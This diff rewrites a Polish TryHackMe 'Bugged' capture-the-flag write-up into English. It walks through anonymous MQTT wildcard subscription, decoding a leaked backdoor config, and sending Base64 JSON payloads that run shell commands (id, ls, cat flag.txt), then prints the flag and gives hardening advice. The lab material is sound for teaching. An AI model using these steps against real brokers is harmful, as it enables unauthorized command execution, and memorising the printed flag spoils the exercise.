@@ -1,46 +1,50 @@
-# TryHackMe – Bugged (Writeup)
+# TryHackMe – Bugged
 
-- **Platforma:** TryHackMe
-- **Pokój:** Bugged
-- **Kategoria:** IoT / Network / MQTT
-- **Adres IP celu:** `10.113.130.6`
-- **Wykorzystane narzędzia:** `nmap`, `mosquitto_sub`, `mosquitto_pub`, CyberChef
-
----
-
-## 1. Podsumowanie (Executive Summary)
-
-Zadanie **Bugged** polegało na przeanalizowaniu ruchu w sieci IoT opartego o protokół **MQTT** (działający na domyślnym, nieszyfrowanym porcie `1883/tcp`). Broker MQTT dopuszczał anonimowe połączenia, co pozwoliło na subskrypcję wszystkich tematów za pomocą symbolu wieloznacznego (`#`).
-
-Dzięki podsłuchowi przechwycono zakodowaną w Base64 konfigurację backdoora działającego na maszynie docelowej. Analiza protokołu wymiany wiadomości wykazała, że usługa przyjmuje na dedykowanym kanale (`sub_topic`) obiekty JSON zakodowane w Base64 i potrafi wykonywać polecenia powłoki systemowej (`CMD`). Wykorzystując tę funkcjonalność, wylistowano zawartość katalogu roboczego i odczytano plik `flag.txt`.
+- **Platform:** TryHackMe
+- **Room:** Bugged
+- **Category:** IoT / Network / MQTT
+- **Target:** `10.113.130.6`
+- **Flags:** `flag.txt`
+- **Key vectors:** Unauthenticated Mosquitto MQTT broker (port `1883/tcp`) → wildcard `#` subscription → Base64-encoded backdoor config leak → Base64 JSON command protocol → OS command execution via `CMD`
 
 ---
 
-## 2. Rekonesans i Enumeracja
+## Summary
 
-### Skanowanie portów
-Wstępny skan maszyny ujawnił otwarty port **1883/tcp**, na którym działał broker **Mosquitto MQTT**:
+The **Bugged** room centers on an IoT network using an unencrypted **MQTT** broker on the default port `1883/tcp`. Because the broker allowed anonymous connections, subscribing to the `#` wildcard exposed all traffic, including a Base64-encoded configuration for a backdoor running on the target.
+
+Analyzing the backdoor's message format showed that it listens on a dedicated `sub_topic` for Base64-encoded JSON payloads and supports executing shell commands via `CMD`. Using that functionality, we enumerated the working directory and retrieved `flag.txt`.
+
+---
+
+## 1. Reconnaissance
+
+### 1.1 Port scanning
+
+An initial `nmap` scan revealed an open **Mosquitto MQTT** broker on port `1883/tcp`:
 
 ```text
 PORT     STATE SERVICE VERSION
 1883/tcp open  mqtt    Mosquitto
 ```
 
-### Podłączenie do brokera MQTT i nasłuch (Wildcard `#`)
-W celu sprawdzenia, czy broker pozwala na anonimowy dostęp oraz czy przesyłane są na nim jakieś wiadomości, uruchomiono nasłuch na wszystkie tematy (`#`) w trybie szczegółowym (`-v`):
+### 1.2 Anonymous MQTT subscription (wildcard `#`)
+
+To check whether the broker permitted anonymous access and inspect active topics, we subscribed to all topics (`#`) in verbose mode (`-v`):
 
 ```bash
 mosquitto_sub -h 10.113.130.6 -p 1883 -t "#" -v
 ```
 
-Połączenie powiodło się bez uwierzytelniania. Na kanale `yR3gPp0r8Y/AGlaMxmHJe/qV66JF5qmH/config` przechwycono wiadomość zakodowaną w Base64:
+The connection succeeded without authentication and immediately captured a Base64-encoded message on `yR3gPp0r8Y/AGlaMxmHJe/qV66JF5qmH/config`:
 
 ```text
 yR3gPp0r8Y/AGlaMxmHJe/qV66JF5qmH/config eyJpZCI6ImNkZDFiMWMwLTFjNDAtNGIwZi04ZTIyLTYxYjM1NzU0OGI3ZCIsInJlZ2lzdGVyZWRfY29tbWFuZHMiOlsiSEVMUCIsIkNNRCIsIlNZUyJdLCJwdWJfdG9waWMiOiJVNHZ5cU5sUXRmLzB2b3ptYVp5TFQvMTVIOVRGNkNIZy9wdWIiLCJzdWJfdG9waWMiOiJYRDJyZlI5QmV6L0dxTXBSU0VvYmgvVHZMUWVoTWcwRS9zdWIifQ==
 ```
 
-### Dekodowanie konfiguracji (CyberChef)
-Przechwycony ciąg Base64 wklejono do narzędzia **CyberChef** (operacja `From Base64`), uzyskując następujący obiekt JSON:
+### 1.3 Decoding the backdoor configuration
+
+Decoding the Base64 payload yielded a JSON configuration object:
 
 ```json
 {
@@ -55,59 +59,54 @@ Przechwycony ciąg Base64 wklejono do narzędzia **CyberChef** (operacja `From B
 }
 ```
 
-Z odczytanej konfiguracji wynikają kluczowe parametry komunikacji:
-- **ID instancji/backdoora:** `cdd1b1c0-1c40-4b0f-8e22-61b357548b7d`
-- **Obsługiwane komendy:** `HELP`, `CMD`, `SYS`
-- **Kanał wyjściowy (`pub_topic`):** `U4vyqNlQtf/0vozmaZyLT/15H9TF6CHg/pub` – tutaj usługa publikuje odpowiedzi.
-- **Kanał wejściowy (`sub_topic`):** `XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub` – tutaj usługa nasłuchuje na polecenia.
+Key communication parameters:
+- **Backdoor ID:** `cdd1b1c0-1c40-4b0f-8e22-61b357548b7d`
+- **Registered commands:** `HELP`, `CMD`, `SYS`
+- **Output topic (`pub_topic`):** `U4vyqNlQtf/0vozmaZyLT/15H9TF6CHg/pub` (where responses are published)
+- **Input topic (`sub_topic`):** `XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub` (where commands are received)
 
 ---
 
-## 3. Analiza Protokołu Komunikacyjnego
+## 2. Protocol Analysis
 
-W osobnym oknie terminala pozostawiono włączony nasłuch na kanale wyjściowym usługi (`pub_topic`) lub ogólny nasłuch `#`:
+In a separate terminal, we subscribed to the backdoor's output topic (`pub_topic`) to observe responses:
 
 ```bash
 mosquitto_sub -h 10.113.130.6 -p 1883 -t "U4vyqNlQtf/0vozmaZyLT/15H9TF6CHg/pub" -v
 ```
 
-### Pierwsza próba wysłania wiadomości (Plaintext JSON)
-W pierwszej próbie opublikowano na kanale `sub_topic` niezшиfrowany (surowy) ładunek JSON:
+### 2.1 Probing the message format (raw JSON)
+
+First, we published an unencoded (raw) JSON payload to `sub_topic`:
 
 ```bash
-mosquitto_pub -h 10.113.130.6 -p 1883 -t "XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub" -m '{"id":"cdd1b1c0-1c40-4b0f-8e22-61b357548b7d", "cmd": "CMD", "arg": "id"}'
+mosquitto_pub -h 10.113.130.6 -p 1883 -t "XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub" \
+  -m '{"id":"cdd1b1c0-1c40-4b0f-8e22-61b357548b7d", "cmd": "CMD", "arg": "id"}'
 ```
 
-W odpowiedzi na kanale `pub_topic` pojawił się komunikat w Base64:
+The service replied on `pub_topic` with a Base64-encoded error message:
 
 ```text
 U4vyqNlQtf/0vozmaZyLT/15H9TF6CHg/pub SW52YWxpZCBtZXNzYWdlIGZvcm1hdC4KRm9ybWF0OiBiYXNlNjQoeyJpZCI6ICI8YmFja2Rvb3IgaWQ+IiwgImNtZCI6ICI8Y29tbWFuZD4iLCAiYXJnIjogIjxhcmd1bWVudD4ifSk=
 ```
 
-Po zdekodowaniu odpowiedzi w **CyberChefie** (`From Base64`) otrzymano informację o błędzie i wymaganym schemacie:
+Decoding it revealed the expected schema:
 
 ```text
 Invalid message format.
 Format: base64({"id": "<backdoor id>", "cmd": "<command>", "arg": "<argument>"})
 ```
 
-### Wysłanie komendy `HELP` (JSON zakodowany w Base64)
-Zgodnie z komunikatem błędu cały obiekt JSON musiał zostać zakodowany w Base64 przed wysłaniem.
+### 2.2 Querying `HELP`
 
-1. **Payload JSON:**
-   ```json
-   {"id": "cdd1b1c0-1c40-4b0f-8e22-61b357548b7d", "cmd": "HELP", "arg": ""}
-   ```
-2. **Zakodowano w CyberChefie (`To Base64`):**
-   ```text
-   eyJpZCI6ICJjZGQxYjFjMC0xYzQwLTRiMGYtOGUyMi02MWIzNTc1NDhiN2QiLCAiY21kIjogIkhFTFAiLCAiYXJnIjogIiJ9
-   ```
-3. **Wysłano za pomocą `mosquitto_pub`:**
-   ```bash
-   mosquitto_pub -h 10.113.130.6 -p 1883 -t "XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub" -m "eyJpZCI6ICJjZGQxYjFjMC0xYzQwLTRiMGYtOGUyMi02MWIzNTc1NDhiN2QiLCAiY21kIjogIkhFTFAiLCAiYXJnIjogIiJ9"
-   ```
+Encoding the JSON payload in Base64 and publishing it to `sub_topic`:
 
-Po odkodowaniu odpowiedzi z kanału `pub_topic` w CyberChefie otrzymano dokumentację komend:
+```bash
+PAYLOAD=$(printf '{"id": "cdd1b1c0-1c40-4b0f-8e22-61b357548b7d", "cmd": "HELP", "arg": ""}' | base64 -w0)
+mosquitto_pub -h 10.113.130.6 -p 1883 -t "XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub" -m "$PAYLOAD"
+```
+
+Decoding the response from `pub_topic` confirmed the available commands:
 
 ```json
 {
@@ -118,81 +117,62 @@ Po odkodowaniu odpowiedzi z kanału `pub_topic` w CyberChefie otrzymano dokument
 
 ---
 
-## 4. Eksploatacja i Zdobycie Flagi
+## 3. Exploitation & Flag Retrieval
 
-Komenda `CMD` pozwala na bezpośrednie uruchamianie poleceń powłoki systemowej przekazywanych w polu `arg`.
+Because `CMD` executes arbitrary shell commands passed in `arg`, we can send Base64-encoded JSON payloads using the same pattern (`printf '...' | base64 -w0` or CyberChef's `To Base64`) and decode the responses from `pub_topic`.
 
-### Krok 1: Sprawdzenie kontekstu użytkownika (`id`)
-1. **Payload JSON:**
-   ```json
-   {"id": "cdd1b1c0-1c40-4b0f-8e22-61b357548b7d", "cmd": "CMD", "arg": "id"}
-   ```
-2. **Base64 (CyberChef `To Base64`):**
-   ```text
-   eyJpZCI6ICJjZGQxYjFjMC0xYzQwLTRiMGYtOGUyMi02MWIzNTc1NDhiN2QiLCAiY21kIjogIkNNRCIsICJhcmciOiAiaWQifQ==
-   ```
-3. **Wysłanie wiadomości:**
-   ```bash
-   mosquitto_pub -h 10.113.130.6 -p 1883 -t "XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub" -m "eyJpZCI6ICJjZGQxYjFjMC0xYzQwLTRiMGYtOGUyMi02MWIzNTc1NDhiN2QiLCAiY21kIjogIkNNRCIsICJhcmciOiAiaWQifQ=="
-   ```
-4. **Odkodowana odpowiedź:**
-   ```text
-   uid=1000(challenge) gid=1000(challenge) groups=1000(challenge)
-   ```
+### 3.1 Confirming code execution (`id`)
 
-### Krok 2: Wylistowanie plików w bieżącym katalogu (`ls`)
-1. **Payload JSON:**
-   ```json
-   {"id": "cdd1b1c0-1c40-4b0f-8e22-61b357548b7d", "cmd": "CMD", "arg": "ls"}
-   ```
-2. **Base64 (CyberChef `To Base64`):**
-   ```text
-   eyJpZCI6ICJjZGQxYjFjMC0xYzQwLTRiMGYtOGUyMi02MWIzNTc1NDhiN2QiLCAiY21kIjogIkNNRCIsICJhcmciOiAibHMifQ==
-   ```
-3. **Wysłanie wiadomości:**
-   ```bash
-   mosquitto_pub -h 10.113.130.6 -p 1883 -t "XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub" -m "eyJpZCI6ICJjZGQxYjFjMC0xYzQwLTRiMGYtOGUyMi02MWIzNTc1NDhiN2QiLCAiY21kIjogIkNNRCIsICJhcmciOiAibHMifQ=="
-   ```
-4. **Odkodowana odpowiedź:**
-   W katalogu roboczym znajdował się plik `flag.txt`.
+Payload:
+```json
+{"id": "cdd1b1c0-1c40-4b0f-8e22-61b357548b7d", "cmd": "CMD", "arg": "id"}
+```
 
-### Krok 3: Odczytanie flagi (`cat flag.txt`)
-1. **Payload JSON:**
-   ```json
-   {"id": "cdd1b1c0-1c40-4b0f-8e22-61b357548b7d", "cmd": "CMD", "arg": "cat flag.txt"}
-   ```
-2. **Base64 (CyberChef `To Base64`):**
-   ```text
-   eyJpZCI6ICJjZGQxYjFjMC0xYzQwLTRiMGYtOGUyMi02MWIzNTc1NDhiN2QiLCAiY21kIjogIkNNRCIsICJhcmciOiAiY2F0IGZsYWcudHh0In0=
-   ```
-3. **Wysłanie wiadomości:**
-   ```bash
-   mosquitto_pub -h 10.113.130.6 -p 1883 -t "XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub" -m "eyJpZCI6ICJjZGQxYjFjMC0xYzQwLTRiMGYtOGUyMi02MWIzNTc1NDhiN2QiLCAiY21kIjogIkNNRCIsICJhcmciOiAiY2F0IGZsYWcudHh0In0="
-   ```
-4. **Odkodowana odpowiedź (Flaga):**
-   ```text
-   flag{18d44fc0707ac8dc8be45bb83db54013}
-   ```
+Decoded response:
+```text
+uid=1000(challenge) gid=1000(challenge) groups=1000(challenge)
+```
+
+### 3.2 Listing files (`ls`)
+
+Payload:
+```json
+{"id": "cdd1b1c0-1c40-4b0f-8e22-61b357548b7d", "cmd": "CMD", "arg": "ls"}
+```
+
+Decoded response showed `flag.txt` in the working directory.
+
+### 3.3 Reading the flag (`cat flag.txt`)
+
+Payload:
+```json
+{"id": "cdd1b1c0-1c40-4b0f-8e22-61b357548b7d", "cmd": "CMD", "arg": "cat flag.txt"}
+```
+
+Decoded response:
+```text
+flag{18d44fc0707ac8dc8be45bb83db54013}
+```
+
+**Flag:** `flag{18d44fc0707ac8dc8be45bb83db54013}`
 
 ---
 
-## 5. Zestawienie wszystkich użytych komend
+## 4. Attack Chain & Root Cause
 
-| Etap | Narzędzie / Komenda | Cel |
-| :--- | :--- | :--- |
-| **1. Nasłuch ogólny** | `mosquitto_sub -h 10.113.130.6 -p 1883 -t "#" -v` | Podsłuch wszystkich tematów na brokerze i przechwycenie konfiguracji z `/config` |
-| **2. Nasłuch odpowiedzi** | `mosquitto_sub -h 10.113.130.6 -p 1883 -t "U4vyqNlQtf/0vozmaZyLT/15H9TF6CHg/pub" -v` | Odbieranie odpowiedzi zwracanych przez backdoora |
-| **3. Test formatu** | `mosquitto_pub -h 10.113.130.6 -p 1883 -t "XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub" -m '{"id":"cdd1b1c0-1c40-4b0f-8e22-61b357548b7d", "cmd": "CMD", "arg": "id"}'` | Wywołanie błędu walidacji, który ujawnił wymóg kodowania Base64 |
-| **4. Wywołanie `HELP`** | `mosquitto_pub -h 10.113.130.6 -p 1883 -t "XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub" -m "<BASE64_HELP>"` | Pobranie opisu dostępnych komend (`HELP`, `CMD`, `SYS`) |
-| **5. Wykonanie `id`** | `mosquitto_pub -h 10.113.130.6 -p 1883 -t "XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub" -m "<BASE64_ID>"` | Potwierdzenie wykonania kodu jako `uid=1000(challenge)` |
-| **6. Wykonanie `ls`** | `mosquitto_pub -h 10.113.130.6 -p 1883 -t "XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub" -m "<BASE64_LS>"` | Zlokalizowanie pliku `flag.txt` |
-| **7. Wykonanie `cat flag.txt`** | `mosquitto_pub -h 10.113.130.6 -p 1883 -t "XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub" -m "<BASE64_CAT_FLAG>"` | Odczytanie flagi końcowej |
+| Stage | Vector | Root cause |
+|---|---|---|
+| Recon | Open MQTT broker on `1883/tcp` | Mosquitto exposed without authentication (`allow_anonymous true`) or TLS. |
+| Config discovery | Wildcard `#` subscription | No topic-level ACLs; any client can subscribe to all topics and read sensitive `/config` messages. |
+| Protocol discovery | Error message disclosure | Verbose validation error revealed the exact Base64 JSON schema required by the service. |
+| Exploitation | Remote command execution via `CMD` | Backdoor service executes untrusted message arguments directly in a system shell. |
 
 ---
 
-## 6. Wnioski i Remediacja (Securing MQTT)
+## 5. Remediation & Takeaways
 
-1. **Wyłączenie anonimowego dostępu:** W konfiguracji brokera Mosquitto należy ustawić `allow_anonymous false` oraz wymusić uwierzytelnianie (login/hasło lub certyfikaty klienckie).
-2. **Kontrola dostępu (ACL):** Wdrożenie reguł ACL ograniczających dostęp klientów wyłącznie do przypisanych im tematów oraz zablokowanie globalnej subskrypcji wildcard (`#`) dla nieuprzywilejowanych użytkowników.
-3. **Szyfrowanie ruchu (MQTTS / TLS):** Przeniesienie usługi z nieszyfrowanego portu `1883` na port `8883` z użyciem TLS.
-4. **Walidacja i eliminacja wykonywania poleceń powłoki:** Nigdy nie należy przekazywać niezaufanych danych z kolejki komunikatów bezpośrednio do powłoki systemowej.
+- **Disable anonymous access:** Set `allow_anonymous false` in Mosquitto and enforce authentication via credentials or client certificates.
+- **Enforce topic ACLs:** Restrict clients to only the topics they need and block global wildcard (`#`) subscriptions for unprivileged accounts.
+- **Encrypt MQTT traffic:** Move from plaintext port `1883` to MQTTS over TLS on port `8883`.
+- **Never treat Base64 as security:** Base64 is encoding, not encryption or authentication; never rely on obfuscated topics or encoded payloads to protect control channels.
+- **Eliminate shell execution:** Never pass untrusted message-queue inputs directly to a system shell.
